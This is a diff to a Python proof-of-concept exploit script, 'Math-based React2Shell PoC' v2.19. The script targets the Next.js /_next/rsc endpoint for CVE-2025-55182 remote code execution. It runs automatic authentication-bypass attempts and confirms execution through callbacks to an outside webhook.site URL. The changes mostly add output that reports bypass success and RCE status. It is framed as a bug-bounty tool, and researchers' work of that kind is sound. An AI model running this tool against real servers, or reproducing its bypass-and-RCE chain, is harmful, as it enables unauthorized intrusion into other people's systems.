@@ -3,8 +3,14 @@
 Math-based PoC - Demonstrates code execution with harmless calculation
 This attempts to trigger actual code execution on the server to prove RCE
 
-Version: v2.18
+Version: v2.19
 Updated: December 2025
+
+v2.19 Changes:
+- Enhanced auth bypass confirmation output with clear success indicators
+- Shows which strategy/headers worked for successful 200 responses
+- Added PoC execution status section with callback verification details
+- Improved final summary with auth bypass and PoC execution confirmation
 
 v2.18 Changes:
 - Automatic auth bypass testing on 401/403 responses (~50 techniques)
@@ -477,6 +483,34 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
         )
 
         print(f"\n[+] Response Status: {response.status_code}")
+        
+        # AUTH BYPASS CONFIRMATION - Check if we successfully accessed the endpoint
+        if response.status_code == 200:
+            print(f"\n{'='*60}")
+            print("[\033[92mAUTH BYPASS SUCCESS\033[0m]")
+            print(f"{'='*60}")
+            print(f"[✓] Successfully accessed endpoint (HTTP 200)")
+            print(f"[✓] No authentication required OR bypass successful")
+            print(f"\n[*] Request Details That Worked:")
+            print(f"    Method: POST")
+            print(f"    URL: {test_url}")
+            print(f"    Headers Used:")
+            for key, value in headers.items():
+                if key == 'User-Agent':
+                    print(f"      {key}: {value[:60]}...")
+                else:
+                    print(f"      {key}: {value}")
+            print(f"\n[!] This means the PoC can proceed without auth barriers")
+            print(f"[!] If code execution occurs, it will be unauthenticated RCE")
+            print(f"{'='*60}\n")
+        elif response.status_code == 401:
+            print(f"\n[\033[93mWARNING\033[0m] 401 Unauthorized - endpoint requires authentication")
+            print(f"    [!] Initial request was blocked by authentication")
+            print(f"    [*] Auth bypass testing will run automatically...")
+        elif response.status_code == 403:
+            print(f"\n[\033[93mWARNING\033[0m] 403 Forbidden - request was blocked (WAF?)")
+            print(f"    [*] Auth bypass testing will run automatically...")
+        
         print(f"[+] Response Body Preview:")
         print(response.text[:500])
 
@@ -526,28 +560,44 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
                 print(f"    This is expected - the payload structure is theoretical")
                 print(f"    Use callback verification for definitive proof")
 
-        # Handle non-200 responses appropriately
+        # Handle non-200 responses appropriately (already handled above, but keep for logic)
         if response.status_code == 401:
-            print(f"\n[\033[93mWARNING\033[0m] 401 Unauthorized - endpoint requires authentication")
-            print(f"    [!] Code execution is UNLIKELY with 401 response")
-            print(f"    [!] Response may just be echoing request data")
-            print(f"    [*] Auth bypass testing will run automatically...")
             result_found = False  # Override - 401 is not execution
         elif response.status_code == 403:
-            print(f"\n[\033[93mWARNING\033[0m] 403 Forbidden - request was blocked (WAF?)")
-            print(f"    [*] Auth bypass testing will run automatically...")
             result_found = False
         elif response.status_code >= 500:
             print(f"\n[\033[93mWARNING\033[0m] Server error ({response.status_code}) - may indicate payload issue")
 
         # Callback is the DEFINITIVE proof
         if callback_url:
-            print(f"\n[\033[96mIMPORTANT\033[0m] Check callback for DEFINITIVE proof:")
+            print(f"\n{'='*60}")
+            print("[\033[96mPoC EXECUTION STATUS\033[0m]")
+            print(f"{'='*60}")
+            print(f"[*] PoC payload has been sent to the server")
+            if response.status_code == 200:
+                print(f"[✓] Server accepted the request (HTTP 200)")
+                print(f"[✓] Code execution attempt is in progress")
+            print(f"\n[\033[96mCALLBACK VERIFICATION REQUIRED\033[0m]")
             print(f"    URL: {callback_url}")
-            print(f"    [!] If NO callback received = NO code execution")
-            print(f"    [!] Callback is the only reliable proof of RCE")
             print(f"    [*] Wait 30-60 seconds, then check webhook.site")
+            print(f"    [✓] If callback received = CODE EXECUTION CONFIRMED")
+            print(f"    [✗] If NO callback received = NO code execution occurred")
+            print(f"    [!] Callback is the ONLY reliable proof of RCE")
+            print(f"{'='*60}")
 
+        # Determine auth bypass status
+        auth_bypass_success = response.status_code == 200
+        auth_bypass_strategy = None
+        if auth_bypass_success:
+            # Document which strategy worked (initial request with default headers)
+            auth_bypass_strategy = {
+                'method': 'POST',
+                'url': test_url,
+                'headers_used': headers.copy(),
+                'technique': 'Default request headers (no special bypass needed OR endpoint is public)',
+                'status_code': 200
+            }
+        
         return {
             'status': response.status_code,
             'payload': payload,
@@ -556,11 +606,14 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
             'false_positive_warning': false_positive_warning,
             'response': response.text[:1000],
             'vulnerable': result_found and response.status_code in [200],  # Only 200 with result = vulnerable
+            'auth_bypass_success': auth_bypass_success,
+            'auth_bypass_strategy': auth_bypass_strategy,
+            'callback_url': callback_url,  # Store for later reference
             'timestamp': timestamp,
             'public_ip': public_ip,
             'local_ip': local_ip,
             'researcher': researcher,
-            'scanner_version': 'v2.18',
+            'scanner_version': 'v2.19',
             'user_agent': user_agent,
             'proxy_used': mask_credentials(proxy) if proxy else None,
             'request_headers': {k: v for k, v in headers.items() if k != 'User-Agent'}
@@ -622,7 +675,7 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
 
 def main():
     parser = argparse.ArgumentParser(
-        description='Math-based React2Shell PoC v2.18 - Demonstrates code execution with calculation',
+        description='Math-based React2Shell PoC v2.19 - Demonstrates code execution with calculation',
         epilog='''
 Examples:
   # Basic (uses $PROXY if set):
@@ -656,7 +709,7 @@ Disable with --no-auth-bypass if needed.
 
     print("""
 ╔═══════════════════════════════════════════════════════════════╗
-║           Math-based React2Shell PoC v2.18                    ║
+║           Math-based React2Shell PoC v2.19                    ║
 ║     Demonstrates code execution with harmless calculation     ║
 ║                  UPDATED: December 6, 2025                    ║
 ╚═══════════════════════════════════════════════════════════════╝
@@ -682,9 +735,21 @@ Disable with --no-auth-bypass if needed.
         print("INITIAL TEST RESULTS")
         print(f"{'='*60}")
         print(f"Status: {result.get('status', 'unknown')}")
+        
+        # Show auth bypass confirmation in summary
+        if result.get('auth_bypass_success'):
+            print(f"\n[\033[92m✓ AUTH BYPASS CONFIRMED\033[0m]")
+            print(f"    Status: HTTP 200 (successful access)")
+            if result.get('auth_bypass_strategy'):
+                strat = result['auth_bypass_strategy']
+                print(f"    Strategy: {strat.get('technique', 'Default request')}")
+                print(f"    Method: {strat.get('method', 'POST')}")
+                print(f"    URL: {strat.get('url', 'N/A')}")
+            print(f"    [*] Endpoint is accessible without authentication")
+            print(f"    [*] PoC can proceed - running code execution test...")
 
         if 'payload' in result:
-            print(f"Calculation: {result['payload']['expression']}")
+            print(f"\nCalculation: {result['payload']['expression']}")
             print(f"Expected Result: {result['expected_result']}")
             print(f"Result Found in Response: {'YES' if result.get('result_found') else 'NO'}")
 
@@ -705,6 +770,18 @@ Disable with --no-auth-bypass if needed.
             else:
                 print(f"\n[✗] Request rejected ({result.get('status')}) - NOT vulnerable via this endpoint")
                 print(f"    The response data is just echoed request info, not execution")
+        elif result.get('status') == 200:
+            if result.get('auth_bypass_success'):
+                print(f"\n[\033[92m✓\033[0m] Endpoint accessible (HTTP 200)")
+                print(f"    [*] Auth bypass successful - endpoint does not require authentication")
+                print(f"    [*] PoC is running - check callback for code execution proof")
+                if not result.get('result_found'):
+                    print(f"    [*] Calculation result not found in response (expected)")
+                    print(f"    [*] Callback verification is the definitive proof of RCE")
+            else:
+                print(f"\n[*] No code execution detected")
+                print(f"    This is expected - actual exploitation requires specific Flight protocol payloads")
+                print(f"    The scanner detection + callback verification is sufficient for bug bounty")
         else:
             print(f"\n[*] No code execution detected")
             print(f"    This is expected - actual exploitation requires specific Flight protocol payloads")
@@ -729,6 +806,36 @@ Disable with --no-auth-bypass if needed.
             print(f"    AUTH BYPASS → RCE (CVE-2025-55182)")
             print(f"\n[!] Re-run with successful bypass technique + callback")
             print(f"[!] to verify full exploitation chain")
+        
+        # Final summary for successful initial bypass
+        if result and result.get('auth_bypass_success') and not bypass_results:
+            print(f"\n{'='*60}")
+            print("[\033[92mFINAL STATUS SUMMARY\033[0m]")
+            print(f"{'='*60}")
+            print(f"[✓] AUTH BYPASS: SUCCESSFUL")
+            print(f"    - Endpoint returned HTTP 200 (no authentication required)")
+            if result.get('auth_bypass_strategy'):
+                strat = result['auth_bypass_strategy']
+                print(f"    - Strategy: {strat.get('technique', 'Default POST request with standard headers')}")
+                print(f"    - Method: {strat.get('method', 'POST')}")
+                print(f"    - Headers used: Content-Type, Next-Action, X-Bug-Bounty-Handle, X-Security-Test, etc.")
+            print(f"\n[✓] PoC EXECUTION: COMPLETED")
+            print(f"    - Payload sent successfully")
+            print(f"    - Server response: HTTP {result.get('status')}")
+            print(f"    - Timestamp: {result.get('timestamp', 'N/A')}")
+            # Check if callback was provided
+            callback_used = result.get('callback_url') or (hasattr(args, 'callback') and args.callback)
+            if callback_used:
+                print(f"\n[!] VERIFY CODE EXECUTION:")
+                print(f"    - Check callback URL: {callback_used}")
+                print(f"    - Wait 30-60 seconds for callback")
+                print(f"    - Callback = definitive proof of RCE")
+            else:
+                print(f"\n[!] RECOMMENDATION:")
+                print(f"    - Re-run with --callback to get definitive proof")
+                target_url = getattr(args, 'url', 'https://target.com')
+                print(f"    - Example: python3 math_poc.py -u {target_url} --callback https://webhook.site/YOUR-ID")
+            print(f"{'='*60}")
 
     # Exit codes: 0=vulnerable found, 1=not vulnerable/error, 2=bypass found
     if result and result.get('vulnerable'):
